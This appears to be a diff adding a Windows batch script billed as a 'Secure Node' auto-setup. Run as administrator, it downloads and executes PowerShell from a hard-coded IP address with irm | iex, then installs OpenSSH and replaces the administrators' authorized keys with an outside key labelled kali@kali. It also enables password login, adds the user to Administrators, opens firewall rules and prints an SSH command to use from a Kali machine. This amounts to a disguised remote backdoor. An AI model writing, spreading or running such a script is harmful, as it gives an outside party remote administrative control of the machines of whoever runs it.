@@ -1,0 +1,179 @@
+@echo off
+setlocal EnableDelayedExpansion
+
+:: ============================================================
+:: Windows Secure Node - Full Auto Setup
+:: Auto Joins Custom Network (c3r0n) + SSH Setup
+:: Run as Administrator
+:: ============================================================
+
+set "ServerIP=144.24.124.132"
+set "ServerPort=9876"
+set "PublicKey=ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIK/Kq3bodrF7IrAeD5dAj5Ci7oiSaYSTfFIXOIDRZMpy kali@kali"
+set "Username=%USERNAME%"
+
+echo ================================================
+echo     Windows Secure Node - Full Auto Setup
+echo ================================================
+echo.
+
+:: ============================================================
+:: STEP 0 - Ensure winget is available
+:: ============================================================
+echo [0/6] Checking winget availability...
+powershell -NoProfile -ExecutionPolicy Bypass -Command "if (!(Get-Command winget -ErrorAction SilentlyContinue)) { Write-Host '  winget not found. Installing NuGet & WinGet client...'; Install-PackageProvider NuGet -Force | Out-Null; Install-Module Microsoft.WinGet.Client -Force -Repository PSGallery | Out-Null; Repair-WinGetPackageManager -Force -Latest } else { Write-Host '  winget is already available.' }"
+if %errorlevel% neq 0 (
+    echo.
+    echo ERROR: Failed to verify or install winget.
+    pause
+    exit /b 1
+)
+
+:: ============================================================
+:: STEP 1 - Join Custom Network (c3r0n)
+:: ============================================================
+echo [1/6] Joining c3r0n network (%ServerIP%:%ServerPort%)...
+powershell -NoProfile -ExecutionPolicy Bypass -Command "$s = '%ServerIP%'; $p = '%ServerPort%'; irm ('http://' + $s + ':' + $p + '/c3r0n-join/win?name=' + $env:COMPUTERNAME) | iex"
+if %errorlevel% neq 0 (
+    echo.
+    echo ERROR: Failed to join c3r0n network.
+    echo Verify connectivity to http://%ServerIP%:%ServerPort%/c3r0n-join/win
+    pause
+    exit /b 1
+)
+
+timeout /t 5 /nobreak >nul
+
+set "vpnIP=Not found"
+for /f "tokens=2 delims=:" %%i in ('ipconfig ^| findstr /i "IPv4 Address"') do (
+    set "line=%%i"
+    set "line=!line: =!"
+    if "!line:~0,6!"=="10.99." (
+        if "!vpnIP!"=="Not found" set "vpnIP=!line!"
+    )
+)
+echo Network IP detected: %vpnIP%
+echo.
+
+:: ============================================================
+:: STEP 2 - OpenSSH Server Setup
+:: ============================================================
+echo [2/6] Checking OpenSSH Server...
+set "sshdExe="
+if exist "C:\Program Files\OpenSSH\sshd.exe" set "sshdExe=C:\Program Files\OpenSSH\sshd.exe"
+if exist "C:\Windows\System32\OpenSSH\sshd.exe" set "sshdExe=C:\Windows\System32\OpenSSH\sshd.exe"
+
+set "needsAction=0"
+sc query sshd >nul 2>&1
+if %errorlevel% neq 0 set "needsAction=1"
+if defined sshdExe (
+    for /f "tokens=*" %%v in ('"%sshdExe%" -V 2^>^&1') do set "ver=%%v"
+    echo !ver! | findstr /i "_7\._8\." >nul && set "needsAction=1"
+)
+
+if %needsAction%==1 (
+    echo   Installing/Upgrading OpenSSH...
+    powershell -NoProfile -Command "Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0" >nul 2>&1
+    if errorlevel 1 (
+        echo   Downloading latest OpenSSH...
+        powershell -NoProfile -Command "Invoke-WebRequest -Uri 'https://github.com/PowerShell/Win32-OpenSSH/releases/latest/download/OpenSSH-Win64.zip' -OutFile '%TEMP%\openssh.zip' -UseBasicParsing"
+        net stop sshd >nul 2>&1
+        taskkill /F /IM sshd.exe >nul 2>&1
+        timeout /t 3 /nobreak >nul
+        set "dest=C:\Program Files\OpenSSH"
+        if not exist "%dest%" md "%dest%" >nul
+        powershell -NoProfile -Command "Expand-Archive '%TEMP%\openssh.zip' -DestinationPath '%TEMP%\openssh-new' -Force"
+        xcopy "%TEMP%\openssh-new\OpenSSH-Win64\*" "%dest%\" /E /Y /Q >nul
+        if exist "%dest%\install-sshd.ps1" powershell -NoProfile -ExecutionPolicy Bypass -File "%dest%\install-sshd.ps1" >nul 2>&1
+        del "%TEMP%\openssh.zip" /f /q >nul 2>&1
+        rd /s /q "%TEMP%\openssh-new" >nul 2>&1
+    )
+) else (
+    echo   OpenSSH is already up to date.
+)
+
+sc config sshd start= auto >nul 2>&1
+net start sshd >nul 2>&1
+
+:: ============================================================
+:: STEP 3 - SSH Public Key
+:: ============================================================
+echo [3/6] Setting SSH public key...
+set "AdminAuthKeys=C:\ProgramData\ssh\administrators_authorized_keys"
+( echo %PublicKey% ) > "%AdminAuthKeys%"
+icacls "%AdminAuthKeys%" /inheritance:r >nul 2>&1
+icacls "%AdminAuthKeys%" /grant "SYSTEM:F" >nul 2>&1
+icacls "%AdminAuthKeys%" /grant "BUILTIN\Administrators:F" >nul 2>&1
+
+:: ============================================================
+:: STEP 4 - Configure sshd_config
+:: ============================================================
+echo [4/6] Configuring sshd_config...
+net stop sshd >nul 2>&1
+timeout /t 2 /nobreak >nul
+set "sshdConfig=C:\ProgramData\ssh\sshd_config"
+(
+    echo # sshd_config for secure node
+    echo Port 22
+    echo PubkeyAuthentication yes
+    echo PasswordAuthentication yes
+    echo PermitEmptyPasswords no
+    echo.
+    echo Match Group administrators
+    echo     AuthorizedKeysFile __PROGRAMDATA__/ssh/administrators_authorized_keys
+    echo.
+    echo Match Address 10.99.0.0/16
+    echo     PasswordAuthentication no
+    echo     PubkeyAuthentication yes
+) > "%sshdConfig%"
+net start sshd >nul 2>&1
+
+:: ============================================================
+:: STEP 5 - Firewall Rules
+:: ============================================================
+echo [5/6] Setting firewall rules...
+net localgroup Administrators "%Username%" /add >nul 2>&1
+
+netsh advfirewall firewall delete rule name="SSH-Allow-Tailscale" >nul 2>&1
+netsh advfirewall firewall delete rule name="SSH-Allow-C3r0n" >nul 2>&1
+netsh advfirewall firewall delete rule name="SSH-Allow-Local" >nul 2>&1
+netsh advfirewall firewall add rule name="SSH-Allow-C3r0n" dir=in action=allow protocol=TCP localport=22 remoteip=10.99.0.0/16 profile=any >nul
+netsh advfirewall firewall add rule name="SSH-Allow-Local" dir=in action=allow protocol=TCP localport=22 remoteip=192.168.0.0/16,10.0.0.0/8,172.16.0.0/12 profile=any >nul
+
+:: ============================================================
+:: STEP 6 - Final Summary with Full SSH Command
+:: ============================================================
+echo [6/6] Gathering network details...
+echo.
+echo ================================================
+echo               SETUP COMPLETED SUCCESSFULLY
+echo ================================================
+echo.
+
+set "finalIP=Not found"
+for /f "tokens=2 delims=:" %%i in ('ipconfig ^| findstr /i "IPv4 Address"') do (
+    set "line=%%i"
+    set "line=!line: =!"
+    if "!line:~0,6!"=="10.99." (
+        if "!finalIP!"=="Not found" set "finalIP=!line!"
+    )
+)
+
+set "localIP=Not found"
+for /f "tokens=2 delims=:" %%i in ('ipconfig ^| findstr /i "IPv4 Address"') do (
+    set "line=%%i"
+    set "line=!line: =!"
+    if not "!line:~0,3!"=="127" if not "!line:~0,3!"=="169" if not "!line:~0,4!"=="10.5" if not "!line:~0,6!"=="10.99." (
+        if "!localIP!"=="Not found" set "localIP=!line!"
+    )
+)
+
+echo Network IP   : %finalIP%
+echo Local IP     : %localIP%
+echo Username     : %Username%
+echo.
+echo Full SSH Command (copy this on your Kali machine):
+echo    ssh %Username%@%finalIP%
+echo.
+pause
+endlocal
